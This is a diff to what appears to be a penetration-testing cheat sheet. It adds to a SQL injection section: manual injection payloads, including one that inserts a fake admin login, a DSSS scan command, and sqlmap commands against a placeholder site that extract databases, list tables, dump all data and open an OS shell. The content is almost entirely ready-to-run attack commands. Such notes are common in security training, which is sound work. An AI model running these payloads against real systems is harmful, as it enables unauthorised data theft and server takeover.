@@ -1347,12 +1347,28 @@ Metasploit:
 
 # SQL Injection
 
+**Detect SQL Injection Vulnerabilities**
+
+**Manually**
+
 `aaa' or 1=1 --`
 
 `aaa';insert into login values ('fakeAdmin','123456'); --`
 
+
+**DSSS**
+
+python3 dsss.py -u "http://vulnwebsite/sectionA.php?id=1" --cookie="[cookie]"
+
+
 **SQLMAP**
 
 `sqlmap -u "http://vulnwebsite/sectionA.php?id=1" --cookie="[cookie]" --dbs` (Extracts databases)
+
+`sqlmap -u "http://vulnwebsite/sectionA.php?id=1" --cookie="[cookie]" -D Database --tables` (Extracts tables)
+
+`sqlmap -u "http://vulnwebsite/sectionA.php?id=1" --cookie="[cookie]" -D Database -T Table --dump` (Dump all data)
+
+`sqlmap -u "http://vulnwebsite/sectionA.php?id=1" --cookie="[cookie]" -D Database -T Table --os-shell` (Get a Shell)
 
 
